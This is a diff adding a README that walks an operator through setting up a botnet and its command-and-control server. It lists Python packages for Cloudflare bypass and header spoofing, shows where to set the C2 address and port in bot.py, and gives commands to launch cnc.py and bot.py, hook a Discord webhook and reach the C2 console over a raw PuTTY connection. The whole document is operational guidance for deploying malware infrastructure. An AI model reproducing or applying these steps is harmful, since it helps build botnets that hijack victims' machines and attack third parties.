@@ -1,0 +1,57 @@
+<--+--[ SETUP BOTNET ]--+-->
+
+# EDITION C2 SERVER
+
+(FOLDER) BOTNETc2_offline_user -->  FOR OFFLINE USER:PASS (READ FILE USER:PASS IN logins.txt)
+(FOLDER)              BOTNETc2 -->  FOR ONLINE USER:PASS (DOWNLOAD USER:PASS IN MYSQL & READ FILE USER:PASS IN logins.txt)
+
+# install packet #
+
+pip install cryptography
+pip install fake_useragent
+pip install fake_headers
+pip install fake-headers
+pip install cfscrape
+pip install cloudscraper
+pip install requests
+pip install ipaddress
+pip install discord-webhook
+pip install PySocks
+
+# change #
+you can change ip and port in bot.py
+if you change botnet port pls change port cnc.py too
+
+EXAMPLE CHANGE
+
+bot.py (file)
++-------------------------------+
+C2_ADDRESS  = "1.1.1.1" <--- change c2 sevrer (if not localhost)
+C2_PORT     = 8185
++--------------------------------+
+
+c2.py (command)
+screen python3 cnc.py 8185
+python3 cnc.py 8185
+
+EXAMPLE CONNECT IF YOU CHANGE IP IN bot.py
+
+  1.1.1.1 = c2 server ip
+127.0.0.1 = localhost ip
+192.0.0.1 = other computer ip
+
+127.0.0.1 ---> 1.1.1.1 |    bot = show    | in ip localhost computer/notebook/vpn
+192.0.0.1 ---> 1.1.1.1 |    bot = show    | not ip localhost computer/notebook/vpn
+  1.1.1.1 ---> 1.1.1.1 | bot = can't show | because can't connect
+
+# setp next #
+vscode/notepad | and next you open in cnc.py and saw this OTP_WEB = "" replace this with OTP_WEB = "link_webhook_discord"
+install | and install program putty https://putty.org/ | if you don't have python program  https://www.python.org/ 
+cmd | cd (path folder BotC2) & start python cnc.py 8080 & start python bot.py & start putty.exe -raw 127.0.0.1 8080
+
+OPEN PUTTY
+GO TO CONNECTION TYPE
+CLICK OTHER SET RAW
+Type Hostname with you ip server ( cnc ) example 127.0.0.1
+and Port it show in console or put 8080
+next click Open
